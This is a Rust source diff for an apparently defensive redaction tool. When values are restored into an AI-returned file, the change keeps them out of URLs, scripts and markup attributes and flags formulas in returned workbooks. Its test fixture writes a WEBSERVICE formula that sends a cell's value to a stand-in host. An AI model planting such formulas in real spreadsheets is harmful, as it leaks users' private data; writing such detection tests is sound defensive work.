@@ -243,6 +243,27 @@ pub struct ExtraOccurrence {
 
 /// Rehydration covers the rated formats (TRD 37.5): every other format, such as
 /// an image, fails closed with a code the interface can name.
+/// Segment kinds a restored value must not enter (F30, F28, F32): opening the
+/// restored file can send their contents to a server.
+fn is_exfiltration_sink(segment_type: &str) -> bool {
+    matches!(
+        segment_type,
+        "html_url" | "html_script" | "html_attribute" | "markdown_url"
+    )
+}
+
+/// True when an adapter's format name and a recorded extension name the same
+/// format. The container records the extension (`md`, `htm`), the adapter its
+/// own name (`markdown`, `html`), so a `.md` file could never be restored.
+fn same_format(adapter: &str, recorded: &str) -> bool {
+    let canonical = |name: &str| match name.to_ascii_lowercase().as_str() {
+        "md" => "markdown".to_string(),
+        "htm" => "html".to_string(),
+        other => other.to_string(),
+    };
+    canonical(adapter) == canonical(recorded)
+}
+
 pub fn ensure_rehydration_format(format_name: &str) -> Result<()> {
     const FIRST_RELEASE: [&str; 10] = [
         "docx", "txt", "md", "markdown", "csv", "json", "html", "pptx", "xlsx", "pdf",
@@ -393,10 +414,7 @@ fn restore_run(
     // TRD 1.4 section 44.2 step 4: the returned document's format must match
     // the one the container was written for.
     let mut adapter = select_rehydration_adapter(returned)?;
-    if !adapter
-        .format_name()
-        .eq_ignore_ascii_case(&payload.document.original_format)
-    {
+    if !same_format(adapter.format_name(), &payload.document.original_format) {
         return Err(RedactifyError::RecoveryFormatMismatch);
     }
     adapter.open()?;
@@ -406,7 +424,8 @@ fn restore_run(
 
     // TRD 1.4 sections 46.2 and 46.4: reconciliation first, then validation
     // of the user's decisions against it.
-    let mut reconciliation_report = reconciliation::analyse(&segments, &unsupported, payload)?;
+    let mut reconciliation_report =
+        reconciliation::analyse_cancellable(&segments, &unsupported, payload, cancel)?;
     // DEF-14 (TRD 44.3): a document marked by another job is refused outright.
     if reconciliation::apply_marker(&mut reconciliation_report, returned, payload)? {
         return Err(RedactifyError::InvalidRestorationRequest(
@@ -662,6 +681,7 @@ fn restore_run(
     // C39 (owner decision, option A): a CSV cell that a spreadsheet would run
     // as a formula keeps its tags, so a restored value cannot feed it.
     let mut formula_kept: HashMap<String, usize> = HashMap::new();
+    let mut sink_kept: HashMap<String, usize> = HashMap::new();
 
     // Apply the replacements segment by segment (TRD 1.4 section 46.2).
     //
@@ -709,6 +729,12 @@ fn restore_run(
                         .starts_with(['=', '+', '-', '@'])
                 {
                     *formula_kept.entry(item.placeholder.clone()).or_default() += 1;
+                    continue;
+                }
+                // F30, F28: a URL, a script or a markup attribute can send a
+                // value out when the restored file is opened; the tag stays.
+                if is_exfiltration_sink(&segment.segment_type) {
+                    *sink_kept.entry(item.placeholder.clone()).or_default() += 1;
                     continue;
                 }
                 replacements.push(TaggedReplacement {
@@ -807,7 +833,8 @@ fn restore_run(
             .iter()
             .filter(|o| o.placeholder == item.placeholder)
             .count()
-            + formula_kept.get(&item.placeholder).copied().unwrap_or(0);
+            + formula_kept.get(&item.placeholder).copied().unwrap_or(0)
+            + sink_kept.get(&item.placeholder).copied().unwrap_or(0);
         let remaining: usize = restored_segments
             .iter()
             .map(|segment| find_occurrences(&segment.content, &item.token).len())
@@ -871,9 +898,29 @@ fn restore_run(
         .collect();
 
     let mut warnings = reconciliation_report.warnings.clone();
+    // C38 (D-177): the returned workbook is untrusted and the restored copy
+    // holds the originals, so any formula in it is flagged before opening.
+    if returned
+        .extension()
+        .is_some_and(|e| e.eq_ignore_ascii_case("xlsx"))
+        && workbook_has_formulas(returned)
+    {
+        warnings.push(
+            "The returned workbook contains formulas. Check that the AI tool added none before \
+             opening the restored file: a formula can send restored values to the internet."
+                .to_string(),
+        );
+    }
     if !formula_kept.is_empty() {
         warnings.push(
             "A placeholder inside a formula cell was not restored; its tag was left in place."
+                .to_string(),
+        );
+    }
+    if !sink_kept.is_empty() {
+        warnings.push(
+            "A placeholder inside a link, a script or a markup attribute was not restored; its tag \
+             was left in place, because opening the file could send the value out."
                 .to_string(),
         );
     }
@@ -1023,10 +1070,7 @@ pub fn preview(returned: &Path, payload: &RecoveryPayload) -> Result<Rehydration
         .ok_or(RedactifyError::InvalidRecoveryFile)?;
     ensure_rehydration_path(returned)?;
     let mut adapter = select_rehydration_adapter(returned)?;
-    if !adapter
-        .format_name()
-        .eq_ignore_ascii_case(&payload.document.original_format)
-    {
+    if !same_format(adapter.format_name(), &payload.document.original_format) {
         return Err(RedactifyError::RecoveryFormatMismatch);
     }
     adapter.open()?;
@@ -1164,6 +1208,33 @@ fn find_occurrences(text: &str, token: &str) -> Vec<(usize, usize)> {
     occurrences
 }
 
+/// Whether any worksheet of the workbook at `path` holds a formula. An
+/// unreadable workbook counts as holding one, so the warning fails closed.
+fn workbook_has_formulas(path: &Path) -> bool {
+    let Ok(file) = std::fs::File::open(path) else {
+        return true;
+    };
+    let Ok(mut archive) = zip::ZipArchive::new(file) else {
+        return true;
+    };
+    let names: Vec<String> = archive
+        .file_names()
+        .filter_map(|n| n.ok().map(|n| n.into_owned()))
+        .filter(|n| n.starts_with("xl/worksheets/") && n.ends_with(".xml"))
+        .collect();
+    names.iter().any(|name| {
+        let Ok(mut entry) = archive.by_name(name) else {
+            return true;
+        };
+        crate::formats::read_member_bounded(&mut entry)
+            .map(|bytes| {
+                let xml = String::from_utf8_lossy(&bytes);
+                xml.contains("<f>") || xml.contains("<f ") || xml.contains("<f/>")
+            })
+            .unwrap_or(true)
+    })
+}
+
 /// Whether a tag nobody restored is still acceptable in the output, given how
 /// often it appeared before and after.
 fn unrestored_tag_intact(returned: usize, restored: usize) -> bool {
@@ -1173,6 +1244,33 @@ fn unrestored_tag_intact(returned: usize, restored: usize) -> bool {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// C38 (D-177): a returned workbook holding a formula is flagged, since a
+    /// formula can send restored values out when the file is opened.
+    #[test]
+    fn a_returned_workbook_with_a_formula_is_flagged() {
+        use std::io::Write;
+        let dir = tempfile::tempdir().unwrap();
+        let write = |name: &str, sheet: &str| {
+            let path = dir.path().join(name);
+            let mut zip = zip::ZipWriter::new(std::fs::File::create(&path).unwrap());
+            zip.start_file(
+                "xl/worksheets/sheet1.xml",
+                zip::write::SimpleFileOptions::default(),
+            )
+            .unwrap();
+            zip.write_all(sheet.as_bytes()).unwrap();
+            zip.finish().unwrap();
+            path
+        };
+        let with = write(
+            "f.xlsx",
+            r#"<c r="A2"><f>WEBSERVICE("https://x/?"&amp;A1)</f></c>"#,
+        );
+        let without = write("n.xlsx", r#"<c r="A2"><v>1</v></c>"#);
+        assert!(workbook_has_formulas(&with));
+        assert!(!workbook_has_formulas(&without));
+    }
 
     /// C12: restore must use the reconciliation's boundary rule, so a tag
     /// glued after a separator (planted, uncounted) is not filled in.
